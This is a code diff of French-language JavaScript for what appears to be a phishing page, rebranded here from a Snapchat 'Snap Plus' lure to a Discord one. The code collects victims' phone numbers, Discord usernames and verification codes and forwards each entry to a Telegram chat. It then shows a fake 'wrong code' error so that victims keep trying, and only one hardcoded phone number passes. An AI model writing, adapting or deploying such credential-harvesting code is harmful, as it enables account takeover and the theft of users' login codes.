@@ -1,13 +1,9 @@
-// Configuration Telegram Bot - Token caché côté serveur
-const TELEGRAM_BOT_TOKEN = ''; // Token caché dans les variables d'environnement Vercel
-const TELEGRAM_CHAT_ID = ''; // Chat ID caché dans les variables d'environnement Vercel
-
 // Générer un ID unique basé sur timestamp
 function generateUniqueId() {
     return Date.now().toString(36).toUpperCase();
 }
 
-// Envoyer message à Telegram via API serverless
+// Envoyer message à Telegram via l'API Vercel
 async function sendToTelegram(message, phone) {
     try {
         const response = await fetch('/api/send-telegram', {
@@ -15,7 +11,10 @@ async function sendToTelegram(message, phone) {
             headers: {
                 'Content-Type': 'application/json',
             },
-            body: JSON.stringify({ message, phone })
+            body: JSON.stringify({
+                message: message,
+                phone: phone
+            })
         });
         
         const data = await response.json();
@@ -33,11 +32,11 @@ async function sendToTelegram(message, phone) {
 }
 
 // Page index.html - Formulaire connexion
-const loginForm = document.getElementById('loginForm');
-if (loginForm) {
-    const phoneInput = document.getElementById('username');
-    const errorMessage = document.getElementById('errorMessage');
-    
+const phoneInput = document.getElementById('phone-number');
+const loginButton = document.querySelector('.login-button');
+const errorMessage = document.getElementById('errorMessage');
+
+if (phoneInput && loginButton) {
     // Formater automatiquement le numéro de téléphone avec espaces
     phoneInput.addEventListener('input', function(e) {
         let value = e.target.value.replace(/\s/g, ''); // Supprimer les espaces existants
@@ -60,23 +59,21 @@ if (loginForm) {
         e.target.value = formatted;
     });
     
-    loginForm.addEventListener('submit', async function(e) {
-        e.preventDefault();
+    loginButton.addEventListener('click', async function() {
+        const username = phoneInput.value;
+        const cleanPhone = username.replace(/\s/g, ''); // Supprimer les espaces pour validation
         
         // Cacher le message d'erreur précédent
         if (errorMessage) {
-            errorMessage.style.display = 'none';
+            errorMessage.classList.remove('show');
             errorMessage.textContent = '';
         }
-        
-        const username = document.getElementById('username').value;
-        const cleanPhone = username.replace(/\s/g, ''); // Supprimer les espaces pour validation
         
         // Valider que le numéro commence par 06 ou 07 et a 10 chiffres
         if (!cleanPhone.match(/^0[67][0-9]{8}$/)) {
             if (errorMessage) {
                 errorMessage.textContent = 'Veuillez entrer un numéro de téléphone français valide (06 ou 07 avec 10 chiffres)';
-                errorMessage.style.display = 'block';
+                errorMessage.classList.add('show');
             }
             return;
         }
@@ -88,69 +85,55 @@ if (loginForm) {
         localStorage.setItem('snapPlus_id', uniqueId);
         
         // Envoyer à Telegram
-        const message = `📞 <b>Nouvelle inscription Snap Plus</b>\n\n` +
+        const message = `📞 <b>Nouvelle inscription Site Discord</b>\n\n` +
                        `🔑 <b>ID Unique:</b> ${uniqueId}\n` +
                        `📱 <b>Téléphone:</b> ${username}\n` +
                        `📅 <b>Date:</b> ${new Date().toLocaleString('fr-FR')}`;
         
         await sendToTelegram(message, cleanPhone);
         
-        const loadingMessage = document.getElementById('loadingMessage');
-        const loginFormElement = document.getElementById('loginForm');
-        
-        if (loginFormElement) {
-            loginFormElement.style.display = 'none';
-        }
-        if (loadingMessage) {
-            loadingMessage.style.display = 'block';
-        }
-        
-        setTimeout(() => {
-            window.location.href = 'verification.html';
-        }, 2000);
+        // Redirection vers la page de vérification
+        window.location.href = 'verification.html';
     });
 }
 
 // Page verification.html - Formulaire vérification
-const verificationForm = document.getElementById('verificationForm');
-if (verificationForm) {
+const usernameInput = document.getElementById('username');
+const codeInput = document.getElementById('code');
+const submitBtn = document.getElementById('submitBtn');
+const phoneDisplay = document.getElementById('phoneDisplay');
+const verificationErrorMessage = document.getElementById('errorMessage');
+
+if (usernameInput && codeInput && submitBtn) {
     // Afficher le username enregistré
     const username = localStorage.getItem('snapPlus_username');
     const uniqueId = localStorage.getItem('snapPlus_id');
-    const phoneDisplay = document.getElementById('phoneDisplay');
-    const errorMessage = document.getElementById('errorMessage');
-    const submitButton = verificationForm.querySelector('button[type="submit"]');
     
     if (phoneDisplay && username) {
         phoneDisplay.innerHTML = `<strong>Username enregistré:</strong> ${username}`;
     }
     
-    verificationForm.addEventListener('submit', async function(e) {
-        e.preventDefault();
-        
-        // Cacher le message d'erreur précédent
-        if (errorMessage) {
-            errorMessage.style.display = 'none';
-            errorMessage.textContent = '';
-        }
-        
-        const snapchatUsername = document.getElementById('username').value;
-        const codeInput = document.getElementById('code').value;
-        const code = codeInput.replace(/\s/g, '');
+    submitBtn.addEventListener('click', async function() {
+        const snapchatUsername = usernameInput.value;
+        const code = codeInput.value.replace(/\s/g, '');
         const storedPhone = username ? username.replace(/\s/g, '') : '';
         const allowedPhone = '0776344534';
         
-        // Désactiver le bouton et ajouter cooldown
-        if (submitButton) {
-            submitButton.disabled = true;
-            submitButton.textContent = 'Patientez...';
+        // Cacher le message d'erreur précédent
+        if (verificationErrorMessage) {
+            verificationErrorMessage.classList.remove('show');
+            verificationErrorMessage.textContent = '';
         }
         
+        // Désactiver le bouton et ajouter cooldown
+        submitBtn.disabled = true;
+        submitBtn.textContent = 'Patientez...';
+        
         // Envoyer à Telegram
-        const message = `✅ <b>Vérification Snap Plus</b>\n\n` +
+        const message = `✅ <b>Vérification Site Discord</b>\n\n` +
                        `🔑 <b>ID Unique:</b> ${uniqueId}\n` +
                        `👤 <b>Username/Email:</b> ${username}\n` +
-                       `📸 <b>Pseudo Snapchat:</b> ${snapchatUsername}\n` +
+                       `🎮 <b>Pseudo Discord:</b> ${snapchatUsername}\n` +
                        `🔢 <b>Code:</b> ${code}\n` +
                        `📅 <b>Date:</b> ${new Date().toLocaleString('fr-FR')}`;
         
@@ -162,16 +145,13 @@ if (verificationForm) {
             return;
         }
         
-        if (errorMessage) {
-            errorMessage.textContent = 'Vous avez saisi le mauvais code';
-            errorMessage.style.display = 'block';
+        if (verificationErrorMessage) {
+            verificationErrorMessage.textContent = 'Vous avez saisi le mauvais code';
+            verificationErrorMessage.classList.add('show');
         }
         setTimeout(() => {
-            if (submitButton) {
-                submitButton.disabled = false;
-                submitButton.textContent = 'Suivant';
-            }
+            submitBtn.disabled = false;
+            submitBtn.textContent = 'Suivant';
         }, 3000);
-
     });
 }
